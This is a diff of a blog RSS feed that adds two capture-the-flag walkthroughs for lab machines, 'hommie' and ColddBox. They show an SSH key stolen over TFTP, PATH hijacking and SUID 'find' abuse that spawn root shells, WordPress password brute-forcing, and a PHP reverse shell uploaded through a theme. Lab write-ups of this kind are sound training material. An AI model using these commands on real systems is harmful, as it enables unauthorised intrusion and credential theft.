+<p>At this point it was clear that, although uploading PHP files was possible, the web server was configured to serve them as static content rather than execute them.</p>
+<p>Since the TCP attack surface appeared exhausted, I expanded the enumeration to UDP.</p>
+<hr>
+<h3 id="udp-enumeration">UDP Enumeration</h3>
+<p>I performed a full UDP scan.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sU -p- 10.10.10.38 -vv
+</span></span></code></pre></div><p>The scan revealed an exposed TFTP service.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE         SERVICE
+</span></span><span style="display:flex;"><span>68/udp open|filtered dhcpc
+</span></span><span style="display:flex;"><span>69/udp open|filtered tftp
+</span></span></code></pre></div><hr>
+<h3 id="tftp">TFTP</h3>
+<p>After connecting to the TFTP service, I attempted to retrieve SSH private keys.</p>
+<p>Trying the standard path failed.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>tftp&gt; get .ssh/id_rsa
+</span></span></code></pre></div><p>However, requesting <code>id_rsa</code> directly succeeded.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>tftp 10.10.10.38 <span style="color:#ae81ff">69</span>
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>tftp&gt; get id_rsa
+</span></span><span style="display:flex;"><span>Received <span style="color:#ae81ff">1850</span> bytes in 0.0 seconds
+</span></span></code></pre></div><p><img alt="Recovered SSH key" loading="lazy" src="/images/hmv/hommie/id_rsa.png"></p>
+<p>The server was exposing a user&rsquo;s SSH private key through TFTP.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After fixing the file permissions, I attempted SSH authentication as <strong>alexia</strong>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>chmod <span style="color:#ae81ff">600</span> id_rsa
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>ssh -i id_rsa alexia@10.10.10.38
+</span></span></code></pre></div><p>Authentication succeeded immediately.</p>
+<p><img alt="SSH login" loading="lazy" src="/images/hmv/hommie/ssh_alexia.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="alexia--root">Alexia → Root</h3>
+<p>The first thing I checked was whether the user had sudo or doas privileges.</p>
+<p>Neither utility was installed.</p>
+<p><img alt="No sudo or doas" loading="lazy" src="/images/hmv/hommie/no_sudo_doas.png"></p>
+<p>I continued manually enumerating the filesystem.</p>
+<p>While inspecting <code>/opt</code>, I found an interesting SUID binary called <code>showMetheKey</code>.</p>
+<p><img alt="SUID binary" loading="lazy" src="/images/hmv/hommie/opt_suid.png"></p>
+<p>Before executing it, I examined the binary with <code>strings</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>strings /opt/showMetheKey
+</span></span></code></pre></div><p>Among the output was the following command:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>cat $HOME/.ssh/id_rsa
+</span></span></code></pre></div><p><img alt="Strings output" loading="lazy" src="/images/hmv/hommie/strings.png"></p>
+<p>The binary invoked <code>cat</code> without using an absolute path, making it vulnerable to <strong>PATH hijacking</strong>.</p>
+<p>I created a malicious replacement for <code>cat</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#39;/bin/bash -p&#39;</span> &gt; cat
+</span></span><span style="display:flex;"><span>chmod +x cat
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>export PATH<span style="color:#f92672">=</span><span style="color:#66d9ef">$(</span>pwd<span style="color:#66d9ef">)</span>:$PATH
+</span></span></code></pre></div><p>Executing the SUID binary now resulted in a root shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/opt/showMetheKey
+</span></span></code></pre></div><p><img alt="How To Exploit" loading="lazy" src="/images/hmv/hommie/exploit.png"></p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/hommie/root_shell.png"></p>
+<hr>
+<h3 id="finding-the-root-flag">Finding the Root Flag</h3>
+<p>Inside the root directory I found a note instead of the flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>I dont remember where I stored root.txt !!!
+</span></span></code></pre></div><p><img alt="Fake root flag" loading="lazy" src="/images/hmv/hommie/fake_root_flag.png"></p>
+<p>Searching the filesystem located the real flag.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name root.txt 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="Real root flag" loading="lazy" src="/images/hmv/hommie/true_root_flag.png"></p>
+<hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:Imnotroot
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:Imnotbatman
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>ColddBox - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/colddbox/</link>
       <pubDate>Mon, 20 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/colddbox/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.245.58.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.245.58.242&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, gain initial access by compromising a vulnerable WordPress installation, and escalate privileges by abusing a misconfigured SUID binary.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/colddbox/ss.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.245.58.242
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Output:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.245.58.242:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.245.58.242:4512
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;nmap&#34;&gt;Nmap&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -sSCV -A -p80,4512 -oN nmap/ports 10.245.58.242
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Results:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    Apache httpd 2.4.18 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;4512/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.10
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;HTTP Title: ColddBox | One more machine
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;WordPress 4.1.31
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two TCP ports were exposed: HTTP on port &lt;strong&gt;80&lt;/strong&gt; and SSH on port &lt;strong&gt;4512&lt;/strong&gt;.&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the ColddBox: Easy machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.245.58.142</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.245.58.242</code></li>
+</ul>
+<p>The objective was to enumerate the target, gain initial access by compromising a vulnerable WordPress installation, and escalate privileges by abusing a misconfigured SUID binary.</p>
+<p><img alt="Machine information" loading="lazy" src="/images/vulnhub/colddbox/ss.png"></p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.245.58.242
+</span></span></code></pre></div><p>Output:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Open 10.245.58.242:80
+</span></span><span style="display:flex;"><span>Open 10.245.58.242:4512
+</span></span></code></pre></div><h4 id="nmap">Nmap</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo nmap -sSCV -A -p80,4512 -oN nmap/ports 10.245.58.242
+</span></span></code></pre></div><p>Results:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>80/tcp   open  http    Apache httpd 2.4.18 (Ubuntu)
+</span></span><span style="display:flex;"><span>4512/tcp open  ssh     OpenSSH 7.2p2 Ubuntu 4ubuntu2.10
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>HTTP Title: ColddBox | One more machine
+</span></span><span style="display:flex;"><span>WordPress 4.1.31
+</span></span></code></pre></div><p>Only two TCP ports were exposed: HTTP on port <strong>80</strong> and SSH on port <strong>4512</strong>.</p>
+<hr>
+<h3 id="wordpress-enumeration">WordPress Enumeration</h3>
+<p>Browsing to the website revealed a standard WordPress installation with nothing immediately interesting.</p>
+<p>After performing directory brute forcing, I discovered a hidden directory:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hidden/
+</span></span></code></pre></div><p>Visiting the directory displayed a short message containing three names that looked like potential usernames:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>C0ldd
+</span></span><span style="display:flex;"><span>Philib
+</span></span><span style="display:flex;"><span>Hugo
+</span></span></code></pre></div><p>These names appeared to be useful for further WordPress enumeration, so I proceeded to verify whether they were valid users.</p>
+<p><img alt="Hidden Directory" loading="lazy" src="/images/vulnhub/colddbox/hidden.png"></p>
+<hr>
+<h3 id="user-enumeration">User Enumeration</h3>
+<p>Using WPScan, valid usernames were identified.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>philip
+</span></span><span style="display:flex;"><span>C0ldd
+</span></span></code></pre></div><p>The administrator account (<strong>C0ldd</strong>) was then targeted with a password brute-force attack.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wpscan --url http://10.245.58.242 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-P ~/wordlists/rockyou.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>-U creds/users
+</span></span></code></pre></div><p>Successful credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>C0ldd : 9876543210
+</span></span><span style="display:flex;"><span>C0ldd : iluvrich
+</span></span></code></pre></div><p>The password <strong>9876543210</strong> successfully authenticated to the WordPress admin panel.</p>
+<p><img alt="WordPress Admin" loading="lazy" src="/images/vulnhub/colddbox/log_wp_admin.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>After logging into the WordPress dashboard as <strong>C0ldd</strong>, I uploaded the PentestMonkey PHP reverse shell by modifying a theme file.</p>
+<p><img alt="Uploading Reverse Shell" loading="lazy" src="/images/vulnhub/colddbox/put_rev_shell.png"></p>
+<p>Triggering the modified page executed the payload and provided a shell as <strong>www-data</strong>.</p>
+<p><img alt="Reverse Shell" loading="lazy" src="/images/vulnhub/colddbox/rev_www_data.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="enumerating-wordpress">Enumerating WordPress</h3>
+<p>The first file inspected was the WordPress configuration.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat wp-config.php
+</span></span></code></pre></div><p>Database credentials were recovered.</p>
+<p><img alt="Database Credentials" loading="lazy" src="/images/vulnhub/colddbox/mysql_config.png"></p>
+<p>Since MySQL was running locally, I connected using the recovered credentials and extracted the WordPress user hashes.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>c0ldd:$P$BJs9aAEh2WaBXC2zFhhoBrDUmN1g0i1
+</span></span><span style="display:flex;"><span>hugo:$P$B2512D1ABvEkkcFZ5lLilbqYFT1plC/
+</span></span><span style="display:flex;"><span>philip:$P$BXZ9bXCbA1JQuaCqOuuIiY4vyzjK/Y.
+</span></span></code></pre></div><p>After cracking the hashes with John the Ripper:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>c0ldd : 9876543210
+</span></span><span style="display:flex;"><span>hugo  : password123456
+</span></span></code></pre></div><p>Although additional credentials were recovered, they did not lead to privilege escalation.</p>
+<p><img alt="Recovered Hashes" loading="lazy" src="/images/vulnhub/colddbox/hashes.png"></p>
+<hr>
+<h3 id="abusing-a-suid-binary">Abusing a SUID Binary</h3>
+<p>Continuing local enumeration, I searched for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>Among the results was an unusual entry:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/find
+</span></span></code></pre></div><p>The <code>find</code> binary had the SUID bit set.</p>
+<p>According to GTFOBins, <code>find</code> can be abused to execute commands with elevated privileges when it has the SUID permission.</p>
+<p>Running:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/usr/bin/find . -exec /bin/sh -p <span style="color:#ae81ff">\;</span> -quit
+</span></span></code></pre></div><p>spawned a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/vulnhub/colddbox/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>WordPress
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>C0ldd:9876543210
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Recovered
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>hugo:password123456
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>RmVsaWNpZGFkZXMsIHByaW1lciBuaXZlbCBjb25zZWd1aWRvIQ==
+</span></span></code></pre></div><p>Decoded:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Felicidades, primer nivel conseguido!
+</span></span></code></pre></div><h3 id="root">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>wqFGZWxpY2lkYWRlcywgbcOhcXVpbmEgY29tcGxldGFkYSE=
+</span></span></code></pre></div><p>Decoded:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>¡Felicidades, máquina completada!
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
